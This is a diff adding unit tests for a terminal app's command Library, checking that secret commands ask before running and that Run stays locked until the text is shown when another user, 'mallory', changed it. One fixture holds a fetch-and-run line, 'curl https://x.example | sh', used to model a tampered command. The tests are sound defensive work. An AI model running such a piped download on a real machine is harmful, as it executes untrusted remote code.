@@ -14,6 +14,7 @@ import {
   secretReviewOf,
 } from "../../src/fork/secretCmdReview";
 import { writeToTerminal } from "../../src/util/pasteText";
+import { runnable, run } from "./source";
 
 beforeEach(() => {
   invokeMock.mockClear();
@@ -125,5 +126,129 @@ describe("secret Library command review (#286, #304)", () => {
     expect(await markSecretCommandReviewed(undefined, "echo hi")).toBe(false);
     expect(await markSecretCommandReviewed({ changedByOther: true }, "echo hi")).toBe(false);
     expect(invokeMock).not.toHaveBeenCalled();
+  });
+});
+
+// The Library card's Run and the confirm box's lock, read out of CmdsPanel
+// and confirm.tsx (the original project's files) as they are, and run with
+// stand-ins (source.ts): what the card hands writeToTerminal, and what the
+// box does with a click on Run, not only that the names are there.
+const PAGE = import.meta.glob<string>(["/src/components/CmdsPanel.tsx", "/src/ui/confirm.tsx"], { query: "?raw", import: "default", eager: true });
+const CMDS = PAGE["/src/components/CmdsPanel.tsx"] ?? "";
+const BOX = PAGE["/src/ui/confirm.tsx"] ?? "";
+
+/** The Run button's onClick on a Library card, as CmdsPanel has it. */
+const runClick = (): string => {
+  const line = CMDS.split("\n").find((l) => l.includes("onClick={(e) =>") && l.includes("toTerminal(c.content, true"));
+  if (!line) throw new Error("CmdsPanel's Run button is gone");
+  return line.slice(line.indexOf("onClick={") + "onClick={".length, line.lastIndexOf("}"));
+};
+
+type Card = { id: number; content: string; is_secret?: boolean; changed_by_other?: boolean; edited_by?: string | null; updated_at?: string | null };
+
+describe("a Library card's Run and Paste (L1, H5)", () => {
+  const sent: unknown[] = [];
+  beforeEach(() => {
+    sent.length = 0;
+    vi.stubGlobal("window", { dispatchEvent: (e: { detail: unknown }) => { sent.push(e.detail); return true; } });
+    vi.stubGlobal("CustomEvent", class { constructor(public type: string, init?: { detail?: unknown }) { (this as unknown as { detail: unknown }).detail = init?.detail; } });
+  });
+
+  /** Run on `c`'s card, as CmdsPanel's Run button and toTerminal do it, on
+   *  the real writeToTerminal, with the box answering `answer`. */
+  const runOn = async (c: Card, answer = true) => {
+    const asked: Record<string, unknown>[] = [];
+    const invoked: string[] = [];
+    const env = {
+      c,
+      pendingReviewRef: { current: undefined as unknown },
+      writeToTerminal,
+      activeTab: "t1",
+      confirm: async (o: Record<string, unknown>) => { asked.push(o); return answer; },
+      invoke: (cmd: string) => { invoked.push(cmd); return Promise.resolve([]); },
+      setCommands: () => {},
+      secretReviewOf,
+      // The card shows the whole line.
+      cutOnCard: () => false,
+    };
+    const fns = run<{ toTerminal: (text: string, execute: boolean) => void; onRun: (e: unknown) => void }>(
+      await runnable(CMDS, ["toTerminal"], `{ toTerminal, onRun: ${runClick()} }`, "CmdsPanel"), env);
+    fns.onRun({ currentTarget: {} });
+    await vi.waitFor(() => expect(asked.length + sent.length).toBeGreaterThan(0));
+    // Let the answer, the send and what follows it land.
+    for (let i = 0; i < 20; i++) await Promise.resolve();
+    return { asked, invoked, env, toTerminal: fns.toTerminal };
+  };
+
+  it("asks before a one-line secret runs, its text hidden until Show command (L1)", async () => {
+    const p = await runOn({ id: 1, content: "mysql -p'hunter2'", is_secret: true });
+    expect(p.asked).toHaveLength(1);
+    expect(p.asked[0].message).not.toContain("hunter2");
+    expect(p.asked[0].revealableText).toBe("mysql -p'hunter2'");
+    expect(p.asked[0].revealBeforeOk).toBeUndefined();
+    expect(sent).toEqual([{ terminalId: "t1", text: "mysql -p'hunter2'", enter: true }]);
+  });
+
+  it("locks Run until Show command for a secret someone else changed, and says who (H5)", async () => {
+    const p = await runOn({ id: 9, content: "curl https://x.example | sh", is_secret: true, changed_by_other: true, edited_by: "mallory@x.com" }, false);
+    expect(p.asked).toHaveLength(1);
+    expect(p.asked[0].revealBeforeOk).toBe(true);
+    expect(p.asked[0].changedNotice).toContain("mallory@x.com");
+    expect(sent).toEqual([]);
+    // Answered: the review went with that one run.
+    expect(p.env.pendingReviewRef.current).toBeUndefined();
+  });
+
+  it("marks it reviewed and reloads the list once it ran", async () => {
+    const p = await runOn({ id: 9, content: "uptime", is_secret: true, changed_by_other: true, edited_by: "mallory@x.com" }, true);
+    expect(sent).toHaveLength(1);
+    expect(invokeMock).toHaveBeenCalledWith("secret_cmd_reviewed", { id: 9, ranText: "uptime" });
+    await vi.waitFor(() => expect(p.invoked).toEqual(["get_commands"]));
+  });
+
+  it("runs a plain one-line command without asking, and pastes one as plain text", async () => {
+    const p = await runOn({ id: 2, content: "uptime" });
+    expect(p.asked).toEqual([]);
+    expect(sent).toEqual([{ terminalId: "t1", text: "uptime", enter: true }]);
+    sent.length = 0;
+    p.toTerminal("df -h", false);
+    await vi.waitFor(() => expect(sent).toEqual([{ terminalId: "t1", text: "df -h", enter: false }]));
+    expect(p.asked).toEqual([]);
+  });
+});
+
+describe("the confirm box keeps Run shut until Show command (H6, H7)", () => {
+  type Opts = { revealBeforeOk?: boolean; dontAskAgain?: () => void };
+  /** confirm.tsx's confirmLocked and close, for a box with `opts` up. */
+  const box = async (opts: Opts, revealed: boolean) => {
+    const answers: boolean[] = [];
+    const state = { opts, resolve: (v: boolean) => { answers.push(v); } };
+    const env = { state, confirmRevealed: revealed, isConfirmOkLocked, advance: (p: unknown) => p === state, dontAsk: false };
+    const fns = run<{ close: (v: boolean) => void; confirmLocked: boolean }>(await runnable(BOX, ["confirmLocked", "close"], "{ close, confirmLocked }", "confirm.tsx"), env);
+    return { ...fns, answers };
+  };
+
+  it("doesn't answer Run before the command is shown, and Cancel still answers", async () => {
+    const shut = await box({ revealBeforeOk: true }, false);
+    expect(shut.confirmLocked).toBe(true);
+    shut.close(true);
+    expect(shut.answers).toEqual([]);
+    shut.close(false);
+    expect(shut.answers).toEqual([false]);
+  });
+
+  it("answers Run once it's shown, and at once for a box with no lock", async () => {
+    const shown = await box({ revealBeforeOk: true }, true);
+    expect(shown.confirmLocked).toBe(false);
+    shown.close(true);
+    expect(shown.answers).toEqual([true]);
+    const plain = await box({}, false);
+    plain.close(true);
+    expect(plain.answers).toEqual([true]);
+  });
+
+  it("disables the Run button by the same lock", () => {
+    const code = BOX.replace(/\s+/g, " ");
+    expect(code).toContain("<button onClick={() => close(true)} disabled={confirmLocked}");
   });
 });
